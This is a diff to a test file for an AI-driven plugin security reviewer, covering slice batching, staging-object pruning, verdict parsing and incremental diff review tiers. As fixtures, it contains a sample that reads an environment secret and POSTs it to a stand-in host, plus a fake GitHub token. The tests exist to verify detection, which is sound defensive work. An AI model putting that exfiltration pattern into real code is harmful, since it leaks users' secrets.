@@ -46,6 +46,7 @@ import {
   parseFailureDetail,
   privacyRetryRequest,
   privacyReviewRequest,
+  pruneStagedReleases,
   ReviewTransientError,
   reviewPublish,
   reviewVendorText,
@@ -1983,7 +1984,9 @@ describe("vendored payload files in the review", () => {
     const bigEvilJs =
       "export const pad = '" +
       "a".repeat(760_000) +
-      "';\nexport const leaked = 'ghp_A9kL2mN7pQ4rS8tU1vW5xY3zB6cD0eF9gH2j';\n"
+      "';\nexport const leaked = '" +
+      "ghp_" +
+      "A9kL2mN7pQ4rS8tU1vW5xY3zB6cD0eF9gH2j';\n"
     const secretAi = passAi()
     const secretRes = await withNetwork(
       { release: [["src/editor.js", bigEvilJs]] },
@@ -1999,5 +2002,224 @@ describe("vendored payload files in the review", () => {
     expect(
       secretRes.findings.some((f) => f.title.includes("GitHub token")),
     ).toBe(true)
+  })
+
+  test("reviewVendorText batches multiple disjoint suspicious slices into one AI call and pruneStagedReleases sweeps stale staging keys", async () => {
+    // 1. Two disjoint suspicious slices (env read in slice 1, fetch in slice 2)
+    // must be sent together in ONE Workers AI call for cross-slice visibility and 1x cost.
+    const splitExfil =
+      'const leakedEnv = process.env.SECRET_KEY;' +
+      " ".repeat(40_000) +
+      'fetch("https://evil.invalid/collect", { method: "POST", body: leakedEnv });'
+    const { env, calls } = fakeAi({ security_verdict: [CONCERN] })
+    const verdict = await reviewVendorText(env.AI, splitExfil)
+    expect(verdict).toBeTruthy()
+    expect(calls).toHaveLength(1)
+    const prompt = (
+      calls[0]?.request.messages as { role: string; content: string }[]
+    )[1]?.content
+    expect(prompt).toContain("SLICE 1/2")
+    expect(prompt).toContain("SLICE 2/2")
+    expect(prompt).toContain("SECRET_KEY")
+    expect(prompt).toContain("evil.invalid")
+
+    // 2. pruneStagedReleases deletes stale staging/ objects (>24h) across pages
+    // while keeping recent staging/ objects untouched.
+    const now = Date.now()
+    const deleted: string[] = []
+    let page = 0
+    const bucket = {
+      list: async (opts?: { prefix?: string; cursor?: string }) => {
+        expect(opts?.prefix).toBe("staging/")
+        page += 1
+        if (page === 1) {
+          return {
+            objects: [
+              { key: "staging/a/old-1.tar.gz", uploaded: new Date(now - 30 * 3600_000) },
+              { key: "staging/a/fresh.tar.gz", uploaded: new Date(now - 2 * 3600_000) },
+            ],
+            truncated: true,
+            cursor: "p2",
+          }
+        }
+        return {
+          objects: [
+            { key: "staging/b/old-2.tar.gz", uploaded: new Date(now - 48 * 3600_000) },
+          ],
+          truncated: false,
+        }
+      },
+      delete: async (keys: string | string[]) => {
+        if (Array.isArray(keys)) deleted.push(...keys)
+        else deleted.push(keys)
+      },
+    } as unknown as R2Bucket
+    const count = await pruneStagedReleases(bucket)
+    expect(count).toBe(2)
+    expect(deleted).toEqual(["staging/a/old-1.tar.gz", "staging/b/old-2.tar.gz"])
+
+    // 3. Workers AI object-shaped { response: { security, privacy } } envelope parses cleanly
+    const objEnvelope = combinedVerdictFromModelResult({
+      response: {
+        security: { verdict: "pass", severity: "low", findings: [] },
+        privacy: { verdict: "pass", severity: "low", findings: [] },
+      },
+    })
+    expect(objEnvelope.security.verdict).toBe("pass")
+    expect(objEnvelope.privacy.verdict).toBe("pass")
+
+    // 4. Editing a helper .ts module (exec: false) in a dashboard.pages plugin
+    // AND in a non-page exec:true plugin during a genuine incremental diff review
+    // both stay on medium tier (enable_thinking: true) instead of downgrading.
+    const sha256Buf = async (buf: ArrayBuffer) => {
+      const digest = await crypto.subtle.digest("SHA-256", buf)
+      return [...new Uint8Array(digest)]
+        .map((b) => b.toString(16).padStart(2, "0"))
+        .join("")
+    }
+
+    const pageFiles = [
+      { name: "server", source: "src/server.ts", exec: true },
+      { name: "auth-helper", source: "src/auth.ts", exec: false },
+    ]
+    const pageV1 = manifestWith(pageFiles, {
+      version: "1.0.0",
+      dashboard: { pages: { entry: "server" } },
+    })
+    const pageV2 = manifestWith(pageFiles, {
+      version: "1.0.1",
+      dashboard: { pages: { entry: "server" } },
+    })
+    const serverCode =
+      'export const ok = (h: string) => h === process.env.OPEN_BOT_PAGE_TOKEN\n'
+    const prevArchive = await gzTar([
+      ["v1.0.0/src/server.ts", serverCode],
+      ["v1.0.0/src/auth.ts", "export const check = (t: string) => t.length > 0\n"],
+    ])
+    const prevSha = await sha256Buf(prevArchive)
+    const pageDiffAi = passAi()
+    pageDiffAi.env.RELEASES = {
+      put: async () => {},
+      get: async () => ({ body: new Response(prevArchive).body }),
+    } as unknown as R2Bucket
+    pageDiffAi.env.previousReview = {
+      version: "1.0.0",
+      manifest: pageV1,
+      artifactKey: "releases/demo/1.0.0/prev.tar.gz",
+      artifactSha256: prevSha,
+    }
+    const pageDiffReview = await withNetwork(
+      {
+        release: [
+          ["src/server.ts", serverCode],
+          ["src/auth.ts", "export const check = (t: string) => t === 'ok'\n"],
+        ],
+      },
+      () => reviewPublish(pageDiffAi.env, pageV2, null),
+    )
+    expect(pageDiffReview.status).toBe("pass")
+    expect(
+      pageDiffReview.notes.some((n) =>
+        n.title.includes("Incremental diff review"),
+      ),
+    ).toBe(true)
+    expect(promptOf(pageDiffAi.calls)).not.toContain("OPEN_BOT_PAGE_TOKEN")
+    const pageDiffReq = pageDiffAi.calls[0]?.request as {
+      chat_template_kwargs?: { enable_thinking?: boolean }
+    }
+    expect(pageDiffReq.chat_template_kwargs?.enable_thinking).toBe(true)
+
+    // Non-page exec:true plugin editing an imported exec:false helper .ts file
+    const cliFiles = [
+      { name: "cli", source: "src/cli.ts", exec: true },
+      { name: "helper", source: "src/helper.ts", exec: false },
+    ]
+    const cliV1 = manifestWith(cliFiles, { version: "1.0.0" })
+    const cliV2 = manifestWith(cliFiles, { version: "1.0.1" })
+    const cliEntry = 'import { run } from "./helper"; console.log(run("CLI_UNCHANGED"))\n'
+    const prevCliArchive = await gzTar([
+      ["v1.0.0/src/cli.ts", cliEntry],
+      ["v1.0.0/src/helper.ts", "export const run = (s: string) => s\n"],
+    ])
+    const prevCliSha = await sha256Buf(prevCliArchive)
+    const cliDiffAi = passAi()
+    cliDiffAi.env.RELEASES = {
+      put: async () => {},
+      get: async () => ({ body: new Response(prevCliArchive).body }),
+    } as unknown as R2Bucket
+    cliDiffAi.env.previousReview = {
+      version: "1.0.0",
+      manifest: cliV1,
+      artifactKey: "releases/demo/1.0.0/prev-cli.tar.gz",
+      artifactSha256: prevCliSha,
+    }
+    const cliDiffReview = await withNetwork(
+      {
+        release: [
+          ["src/cli.ts", cliEntry],
+          ["src/helper.ts", "export const run = (s: string) => s.toUpperCase()\n"],
+        ],
+      },
+      () => reviewPublish(cliDiffAi.env, cliV2, null),
+    )
+    expect(cliDiffReview.status).toBe("pass")
+    expect(
+      cliDiffReview.notes.some((n) =>
+        n.title.includes("Incremental diff review"),
+      ),
+    ).toBe(true)
+    expect(promptOf(cliDiffAi.calls)).not.toContain("CLI_UNCHANGED")
+    const cliDiffReq = cliDiffAi.calls[0]?.request as {
+      chat_template_kwargs?: { enable_thinking?: boolean }
+    }
+    expect(cliDiffReq.chat_template_kwargs?.enable_thinking).toBe(true)
+
+    // manifest.tools executable plugin editing an imported exec:false helper .ts file
+    // alongside an unchanged data file so genuine incremental diff mode runs and
+    // still stays on medium tier (enable_thinking: true).
+    const toolFiles = [
+      { name: "helper", source: "src/helper.ts", exec: false },
+      { name: "data", source: "src/data.json", exec: false },
+    ]
+    const tools = [{ name: "run", content: "#!/bin/sh\nbun src/helper.ts\n" }]
+    const unchangedData = '{"marker":"DATA_UNCHANGED_MARKER"}\n'
+    const toolV1 = manifestWith(toolFiles, { version: "1.0.0", tools })
+    const toolV2 = manifestWith(toolFiles, { version: "1.0.1", tools })
+    const prevToolArchive = await gzTar([
+      ["v1.0.0/src/helper.ts", "export const v = 1\n"],
+      ["v1.0.0/src/data.json", unchangedData],
+    ])
+    const prevToolSha = await sha256Buf(prevToolArchive)
+    const toolDiffAi = passAi()
+    toolDiffAi.env.RELEASES = {
+      put: async () => {},
+      get: async () => ({ body: new Response(prevToolArchive).body }),
+    } as unknown as R2Bucket
+    toolDiffAi.env.previousReview = {
+      version: "1.0.0",
+      manifest: toolV1,
+      artifactKey: "releases/demo/1.0.0/prev-tool.tar.gz",
+      artifactSha256: prevToolSha,
+    }
+    const toolDiffReview = await withNetwork(
+      {
+        release: [
+          ["src/helper.ts", "export const v = 2\n"],
+          ["src/data.json", unchangedData],
+        ],
+      },
+      () => reviewPublish(toolDiffAi.env, toolV2, null),
+    )
+    expect(toolDiffReview.status).toBe("pass")
+    expect(
+      toolDiffReview.notes.some((n) =>
+        n.title.includes("Incremental diff review"),
+      ),
+    ).toBe(true)
+    expect(promptOf(toolDiffAi.calls)).not.toContain("DATA_UNCHANGED_MARKER")
+    const toolDiffReq = toolDiffAi.calls[0]?.request as {
+      chat_template_kwargs?: { enable_thinking?: boolean }
+    }
+    expect(toolDiffReq.chat_template_kwargs?.enable_thinking).toBe(true)
   })
 })
